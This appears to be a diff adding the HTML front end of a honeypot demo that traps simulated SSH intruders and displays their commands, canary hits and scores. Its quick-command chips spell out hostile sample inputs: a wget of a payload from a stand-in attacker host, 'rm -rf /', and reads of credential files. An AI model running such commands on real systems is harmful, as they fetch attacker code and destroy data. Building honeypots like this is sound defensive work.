@@ -1,0 +1,674 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Honeypot Dungeon — Interactive SSH Trap &amp; Arcade Telemetry</title>
+  <style>
+    :root {
+      --bg-deep: #070b14;
+      --bg-card: #101829;
+      --bg-panel: #0b1120;
+      --border: #1e293b;
+      --text: #e2e8f0;
+      --muted: #94a3b8;
+      --cyan: #38bdf8;
+      --purple: #8b5cf6;
+      --purple-hover: #7c3aed;
+      --blue: #0284c7;
+      --blue-hover: #0369a1;
+      --green: #34d399;
+      --red: #f87171;
+      --amber: #fbbf24;
+      --amber-bg: rgba(245, 158, 11, 0.08);
+      --amber-border: rgba(245, 158, 11, 0.35);
+    }
+
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: Inter, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: radial-gradient(circle at top, #131c33 0%, var(--bg-deep) 60%);
+      color: var(--text);
+      min-height: 100vh;
+      padding: 24px 16px 40px;
+    }
+
+    .container {
+      max-width: 1240px;
+      margin: 0 auto;
+      display: flex;
+      flex-direction: column;
+      gap: 18px;
+    }
+
+    .card {
+      background: rgba(16, 24, 41, 0.92);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 20px 22px;
+      box-shadow: 0 18px 45px rgba(0, 0, 0, 0.45);
+    }
+
+    .hero-top {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      margin-bottom: 14px;
+    }
+
+    h1 {
+      margin: 0;
+      font-size: 1.45rem;
+      font-weight: 700;
+      letter-spacing: -0.01em;
+      color: #f8fafc;
+    }
+
+    .subtitle {
+      margin: 4px 0 0;
+      font-size: 0.9rem;
+      color: var(--muted);
+    }
+
+    .badge-row {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 5px 12px;
+      border-radius: 999px;
+      font-size: 0.78rem;
+      font-weight: 600;
+      border: 1px solid rgba(56, 189, 248, 0.35);
+      background: rgba(56, 189, 248, 0.08);
+      color: var(--cyan);
+    }
+
+    .pill.live {
+      border-color: rgba(52, 211, 153, 0.4);
+      background: rgba(52, 211, 153, 0.1);
+      color: var(--green);
+    }
+
+    .notice {
+      background: var(--amber-bg);
+      border: 1px solid var(--amber-border);
+      color: #fde68a;
+      border-radius: 10px;
+      padding: 10px 14px;
+      font-size: 0.85rem;
+      margin-bottom: 16px;
+    }
+
+    .controls {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px;
+      align-items: center;
+    }
+
+    input[type="text"] {
+      background: var(--bg-panel);
+      border: 1px solid #334155;
+      color: var(--text);
+      border-radius: 8px;
+      padding: 10px 13px;
+      font-size: 0.92rem;
+      outline: none;
+    }
+
+    input[type="text"]:focus {
+      border-color: var(--cyan);
+      box-shadow: 0 0 0 2px rgba(56, 189, 248, 0.2);
+    }
+
+    button {
+      border: none;
+      border-radius: 8px;
+      padding: 10px 16px;
+      font-size: 0.9rem;
+      font-weight: 600;
+      cursor: pointer;
+      color: #fff;
+      transition: transform 0.08s ease, background 0.15s ease, opacity 0.15s ease;
+    }
+
+    button:active { transform: translateY(1px); }
+    button:disabled { opacity: 0.55; cursor: not-allowed; }
+
+    .btn-primary { background: var(--blue); }
+    .btn-primary:hover:not(:disabled) { background: var(--blue-hover); }
+
+    .btn-demo { background: var(--purple); }
+    .btn-demo:hover:not(:disabled) { background: var(--purple-hover); }
+
+    .btn-ghost {
+      background: #1e293b;
+      color: #cbd5e1;
+      border: 1px solid #334155;
+    }
+    .btn-ghost:hover:not(:disabled) { background: #334155; }
+
+    .status-line {
+      margin-top: 10px;
+      font-size: 0.85rem;
+      color: var(--cyan);
+      min-height: 20px;
+    }
+
+    .kpi-grid {
+      display: grid;
+      grid-template-columns: repeat(5, minmax(0, 1fr));
+      gap: 12px;
+    }
+
+    @media (max-width: 900px) {
+      .kpi-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+    }
+
+    .kpi {
+      background: var(--bg-panel);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 12px 14px;
+    }
+
+    .kpi-label { font-size: 0.75rem; color: var(--muted); text-transform: uppercase; letter-spacing: 0.05em; }
+    .kpi-val { font-size: 1.45rem; font-weight: 700; margin-top: 4px; color: #f8fafc; }
+    .kpi-val.green { color: var(--green); }
+    .kpi-val.red { color: var(--red); }
+    .kpi-val.amber { color: var(--amber); }
+
+    .main-grid {
+      display: grid;
+      grid-template-columns: 1.05fr 1fr;
+      gap: 18px;
+      align-items: start;
+    }
+
+    @media (max-width: 980px) {
+      .main-grid { grid-template-columns: 1fr; }
+    }
+
+    .panel-title {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin: 0 0 12px;
+      font-size: 1rem;
+      font-weight: 700;
+      color: #f1f5f9;
+    }
+
+    .meta-tags {
+      display: flex;
+      gap: 8px;
+      flex-wrap: wrap;
+      font-size: 0.78rem;
+      color: var(--muted);
+    }
+
+    .tag {
+      background: #0f172a;
+      border: 1px solid #334155;
+      border-radius: 6px;
+      padding: 2px 8px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    }
+
+    .terminal-box {
+      background: #050811;
+      border: 1px solid #1e293b;
+      border-radius: 10px;
+      padding: 14px;
+      height: 360px;
+      overflow-y: auto;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 0.84rem;
+      line-height: 1.45;
+      white-space: pre-wrap;
+      word-break: break-word;
+      color: #cbd5e1;
+    }
+
+    .term-cmd { color: #38bdf8; font-weight: 600; }
+    .term-canary { color: #f87171; }
+    .term-trap { color: #fbbf24; }
+    .term-info { color: #34d399; }
+
+    .term-input-row {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      margin-top: 10px;
+    }
+
+    .prompt-label {
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 0.84rem;
+      color: var(--green);
+      white-space: nowrap;
+    }
+
+    .term-input-row input {
+      flex: 1;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 0.86rem;
+    }
+
+    .quick-chips {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      margin-top: 10px;
+    }
+
+    .chip {
+      background: #131d33;
+      border: 1px solid #2b3a55;
+      color: #cbd5e1;
+      border-radius: 999px;
+      padding: 4px 10px;
+      font-size: 0.76rem;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      cursor: pointer;
+    }
+    .chip:hover { border-color: var(--cyan); color: #fff; }
+    .chip.canary { border-color: rgba(248, 113, 113, 0.45); color: #fca5a5; }
+    .chip.trap { border-color: rgba(251, 191, 36, 0.45); color: #fde68a; }
+
+    .tables-stack {
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.83rem;
+    }
+
+    th {
+      text-align: left;
+      color: var(--muted);
+      font-weight: 600;
+      font-size: 0.75rem;
+      text-transform: uppercase;
+      letter-spacing: 0.04em;
+      padding: 6px 8px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    td {
+      padding: 7px 8px;
+      border-bottom: 1px solid rgba(30, 41, 59, 0.6);
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      vertical-align: top;
+    }
+
+    .badge-canary {
+      background: rgba(248, 113, 113, 0.15);
+      color: var(--red);
+      border: 1px solid rgba(248, 113, 113, 0.4);
+      padding: 2px 7px;
+      border-radius: 6px;
+      font-size: 0.74rem;
+      font-weight: 600;
+    }
+
+    .badge-trap {
+      background: rgba(251, 191, 36, 0.15);
+      color: var(--amber);
+      border: 1px solid rgba(251, 191, 36, 0.4);
+      padding: 2px 7px;
+      border-radius: 6px;
+      font-size: 0.74rem;
+      font-weight: 600;
+    }
+
+    .badge-explore {
+      color: var(--green);
+      font-size: 0.75rem;
+    }
+
+    .empty-row { color: var(--muted); text-align: center; padding: 14px 8px; font-family: inherit; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="card">
+      <div class="hero-top">
+        <div>
+          <h1>Honeypot Dungeon — Interactive SSH Trap &amp; Arcade Telemetry</h1>
+          <p class="subtitle">Traps unauthorized SSH intruders in an endless procedural Linux dungeon while logging telemetry live.</p>
+        </div>
+        <div class="badge-row">
+          <span class="pill">Cybersecurity Demo UI</span>
+          <span id="sshBadge" class="pill live">Web Simulator Ready</span>
+        </div>
+      </div>
+
+      <div class="notice">
+        <strong>Ethical &amp; Safety Notice:</strong> 100% isolated in-memory simulation. Commands typed in the trapped shell never touch the host OS, real filesystem, or real network.
+      </div>
+
+      <div class="controls">
+        <input id="usernameInput" type="text" value="admin" placeholder="SSH username (e.g. admin, root)" style="width: 220px;" />
+        <button id="launchBtn" class="btn-primary" onclick="startBrowserSession()">Launch Trapped Shell</button>
+        <button id="demoBtn" class="btn-demo" onclick="runSafeBotDemo()">Run Safe Bot Demo</button>
+        <button id="clearBtn" class="btn-ghost" onclick="clearLogs()">Clear Demo Logs</button>
+      </div>
+      <div id="statusLine" class="status-line">Ready. Click "Launch Trapped Shell" to explore yourself, or "Run Safe Bot Demo" to simulate 3 attackers.</div>
+    </div>
+
+    <div class="kpi-grid">
+      <div class="kpi"><div class="kpi-label">Total Sessions</div><div id="kpiSessions" class="kpi-val">0</div></div>
+      <div class="kpi"><div class="kpi-label">Active Traps</div><div id="kpiActive" class="kpi-val green">0</div></div>
+      <div class="kpi"><div class="kpi-label">Commands Logged</div><div id="kpiCmds" class="kpi-val">0</div></div>
+      <div class="kpi"><div class="kpi-label">Canaries Opened</div><div id="kpiCanaries" class="kpi-val red">0</div></div>
+      <div class="kpi"><div class="kpi-label">Traps Triggered</div><div id="kpiTraps" class="kpi-val amber">0</div></div>
+    </div>
+
+    <div class="main-grid">
+      <div class="card">
+        <div class="panel-title">
+          <span>Interactive Trapped SSH Terminal</span>
+          <div class="meta-tags">
+            <span class="tag" id="tagCwd">CWD: /home/admin</span>
+            <span class="tag" id="tagDepth">Depth: L2</span>
+            <span class="tag" id="tagKeys">Keys: 0</span>
+          </div>
+        </div>
+
+        <div id="terminalBox" class="terminal-box">Click "Launch Trapped Shell" above to step inside the honeypot as an intruder...</div>
+
+        <div class="term-input-row">
+          <span id="promptLabel" class="prompt-label">admin@prod-bastion-04:~$</span>
+          <input id="cmdInput" type="text" placeholder="Type a Linux command (e.g. ls -la, cat passwords.txt, cd /opt/vault)..." disabled />
+          <button id="sendBtn" class="btn-primary" onclick="sendCommand()" disabled>Send</button>
+        </div>
+
+        <div class="quick-chips">
+          <span class="chip" onclick="quickRun('ls -la')">ls -la</span>
+          <span class="chip canary" onclick="quickRun('cat passwords.txt')">cat passwords.txt</span>
+          <span class="chip" onclick="quickRun('cat .rusty_iron.key')">cat .rusty_iron.key</span>
+          <span class="chip" onclick="quickRun('cd /opt/vault')">cd /opt/vault</span>
+          <span class="chip" onclick="quickRun('cd sanctum_sealed')">cd sanctum_sealed</span>
+          <span class="chip canary" onclick="quickRun('cat aws_credentials.csv')">cat aws_credentials.csv</span>
+          <span class="chip trap" onclick="quickRun('wget http://evil.example/payload.sh')">wget ...</span>
+          <span class="chip trap" onclick="quickRun('rm -rf /')">rm -rf /</span>
+          <span class="chip" onclick="quickRun('exit')">exit</span>
+        </div>
+      </div>
+
+      <div class="tables-stack">
+        <div class="card">
+          <div class="panel-title"><span>Hall of Shame // High Scores</span></div>
+          <table>
+            <thead>
+              <tr><th>Rank</th><th>Attacker IP</th><th>Depth</th><th>Canaries</th><th>Traps</th><th>Score</th></tr>
+            </thead>
+            <tbody id="leaderboardBody">
+              <tr><td colspan="6" class="empty-row">No attacker scores recorded yet.</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="card">
+          <div class="panel-title"><span>Active Trapped Sessions</span></div>
+          <table>
+            <thead>
+              <tr><th>IP</th><th>User</th><th>Depth</th><th>Cmds</th><th>Chamber</th></tr>
+            </thead>
+            <tbody id="activeBody">
+              <tr><td colspan="5" class="empty-row">Awaiting intruders...</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="panel-title"><span>Live Attacker Feed &amp; Canary Triggers</span></div>
+      <table>
+        <thead>
+          <tr><th>Time</th><th>IP</th><th>User</th><th>Lvl</th><th>Command</th><th>Alert</th></tr>
+        </thead>
+        <tbody id="feedBody">
+          <tr><td colspan="6" class="empty-row">No commands logged yet.</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <script>
+    let currentSessionId = null;
+
+    function escapeHtml(str) {
+      return String(str)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;");
+    }
+
+    function appendTerminal(text, cls = "") {
+      const box = document.getElementById("terminalBox");
+      const span = document.createElement("span");
+      if (cls) span.className = cls;
+      span.textContent = text + "\n";
+      box.appendChild(span);
+      box.scrollTop = box.scrollHeight;
+    }
+
+    function setTerminalActive(active) {
+      document.getElementById("cmdInput").disabled = !active;
+      document.getElementById("sendBtn").disabled = !active;
+      if (active) document.getElementById("cmdInput").focus();
+    }
+
+    async function startBrowserSession() {
+      const username = document.getElementById("usernameInput").value.trim() || "admin";
+      if (currentSessionId) {
+        await fetch("/api/session/end", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ session_id: currentSessionId }),
+        }).catch(() => {});
+      }
+
+      const res = await fetch("/api/session/start", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ username }),
+      });
+      const data = await res.json();
+      currentSessionId = data.session_id;
+
+      const box = document.getElementById("terminalBox");
+      box.innerHTML = "";
+      appendTerminal(data.banner.trim(), "term-info");
+      document.getElementById("promptLabel").textContent = data.prompt.trim();
+      document.getElementById("tagCwd").textContent = "CWD: " + data.cwd;
+      document.getElementById("tagDepth").textContent = "Depth: L" + data.depth;
+      document.getElementById("tagKeys").textContent = "Keys: " + data.keyring.length;
+      document.getElementById("statusLine").textContent = `Trapped shell active (session ${currentSessionId}). Try exploring or clicking quick commands below.`;
+      setTerminalActive(true);
+      refreshSnapshot();
+    }
+
+    async function sendCommand(overrideCmd = null) {
+      if (!currentSessionId) {
+        await startBrowserSession();
+      }
+      const input = document.getElementById("cmdInput");
+      const cmd = overrideCmd !== null ? overrideCmd : input.value;
+      if (!cmd.trim()) return;
+      if (overrideCmd === null) input.value = "";
+
+      const promptText = document.getElementById("promptLabel").textContent;
+      appendTerminal(`${promptText} ${cmd}`, "term-cmd");
+
+      const res = await fetch("/api/session/exec", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ session_id: currentSessionId, command: cmd }),
+      });
+      const data = await res.json();
+      if (!res.ok) {
+        appendTerminal(data.error || "Session error", "term-canary");
+        setTerminalActive(false);
+        currentSessionId = null;
+        return;
+      }
+
+      if (data.output) {
+        let cls = "";
+        if (data.canary_triggered) cls = "term-canary";
+        else if (data.trap_triggered) cls = "term-trap";
+        appendTerminal(data.output, cls);
+      }
+
+      document.getElementById("promptLabel").textContent = data.prompt.trim();
+      document.getElementById("tagCwd").textContent = "CWD: " + data.cwd;
+      document.getElementById("tagDepth").textContent = "Depth: L" + data.depth;
+      document.getElementById("tagKeys").textContent = "Keys: " + data.keyring.length;
+
+      if (data.closed) {
+        setTerminalActive(false);
+        currentSessionId = null;
+        document.getElementById("statusLine").textContent = "Shell session closed. Click 'Launch Trapped Shell' to start a new one.";
+      }
+      refreshSnapshot();
+    }
+
+    function quickRun(cmd) {
+      sendCommand(cmd);
+    }
+
+    async function runSafeBotDemo() {
+      const btn = document.getElementById("demoBtn");
+      btn.disabled = true;
+      document.getElementById("statusLine").textContent = "Running 3 simulated attacker bots (root, ubuntu, admin)...";
+      try {
+        const res = await fetch("/api/demo/run", { method: "POST" });
+        const data = await res.json();
+        if (!res.ok) {
+          document.getElementById("statusLine").textContent = data.error || "Demo run failed.";
+        } else {
+          document.getElementById("statusLine").textContent =
+            `Safe Bot Demo complete (${data.bots_simulated} bots). Total sessions: ${data.total_sessions}, Canaries: ${data.total_canaries}, Traps: ${data.total_traps}.`;
+        }
+      } finally {
+        btn.disabled = false;
+        refreshSnapshot();
+      }
+    }
+
+    async function clearLogs() {
+      await fetch("/api/demo/clear", { method: "POST" });
+      currentSessionId = null;
+      setTerminalActive(false);
+      document.getElementById("terminalBox").textContent = 'Logs cleared. Click "Launch Trapped Shell" or "Run Safe Bot Demo".';
+      document.getElementById("statusLine").textContent = "Database reset to clean demo state.";
+      refreshSnapshot();
+    }
+
+    function fmtTime(ts) {
+      return new Date(ts * 1000).toLocaleTimeString([], { hour12: false });
+    }
+
+    async function refreshSnapshot() {
+      try {
+        const res = await fetch("/api/snapshot");
+        const data = await res.json();
+
+        document.getElementById("kpiSessions").textContent = data.total_sessions;
+        document.getElementById("kpiActive").textContent = data.active_sessions_count;
+        document.getElementById("kpiCmds").textContent = data.total_commands;
+        document.getElementById("kpiCanaries").textContent = data.total_canaries;
+        document.getElementById("kpiTraps").textContent = data.total_traps;
+
+        const sshBadge = document.getElementById("sshBadge");
+        sshBadge.textContent = data.ssh_listening
+          ? `SSH Port ${data.ssh_port} Online + Web UI`
+          : "Web Simulator Online";
+
+        const lbBody = document.getElementById("leaderboardBody");
+        if (!data.leaderboard.length) {
+          lbBody.innerHTML = '<tr><td colspan="6" class="empty-row">No attacker scores recorded yet.</td></tr>';
+        } else {
+          const ranks = ["1ST", "2ND", "3RD"];
+          lbBody.innerHTML = data.leaderboard.map((row, i) => `
+            <tr>
+              <td>${ranks[i] || (i + 1) + "TH"}</td>
+              <td>${escapeHtml(row.ip_address)}</td>
+              <td>L${row.max_depth}</td>
+              <td>${row.total_canaries}</td>
+              <td>${row.total_traps}</td>
+              <td style="color:#34d399;font-weight:700">${row.score.toLocaleString()}</td>
+            </tr>
+          `).join("");
+        }
+
+        const activeBody = document.getElementById("activeBody");
+        if (!data.active_sessions.length) {
+          activeBody.innerHTML = '<tr><td colspan="5" class="empty-row">Awaiting intruders...</td></tr>';
+        } else {
+          activeBody.innerHTML = data.active_sessions.map((s) => `
+            <tr>
+              <td>${escapeHtml(s.ip_address)}</td>
+              <td>${escapeHtml(s.username)}</td>
+              <td>L${s.max_depth_reached}</td>
+              <td>${s.commands_count}</td>
+              <td>${escapeHtml(s.current_cwd)}</td>
+            </tr>
+          `).join("");
+        }
+
+        const feedBody = document.getElementById("feedBody");
+        if (!data.recent_events.length) {
+          feedBody.innerHTML = '<tr><td colspan="6" class="empty-row">No commands logged yet.</td></tr>';
+        } else {
+          feedBody.innerHTML = data.recent_events.map((ev) => {
+            let alertHtml = '<span class="badge-explore">explore</span>';
+            if (ev.canary_file) {
+              alertHtml = `<span class="badge-canary">CANARY: ${escapeHtml(ev.canary_file)}</span>`;
+            } else if (ev.trap_name) {
+              alertHtml = `<span class="badge-trap">TRAP: ${escapeHtml(ev.trap_name)}</span>`;
+            }
+            return `
+              <tr>
+                <td>${fmtTime(ev.timestamp)}</td>
+                <td>${escapeHtml(ev.ip_address)}</td>
+                <td>${escapeHtml(ev.username)}</td>
+                <td>L${ev.depth}</td>
+                <td>${escapeHtml(ev.raw_command)}</td>
+                <td>${alertHtml}</td>
+              </tr>
+            `;
+          }).join("");
+        }
+      } catch (err) {
+        // Ignore transient polling errors
+      }
+    }
+
+    document.getElementById("cmdInput").addEventListener("keydown", (e) => {
+      if (e.key === "Enter") sendCommand();
+    });
+
+    refreshSnapshot();
+    setInterval(refreshSnapshot, 1200);
+  </script>
+</body>
+</html>
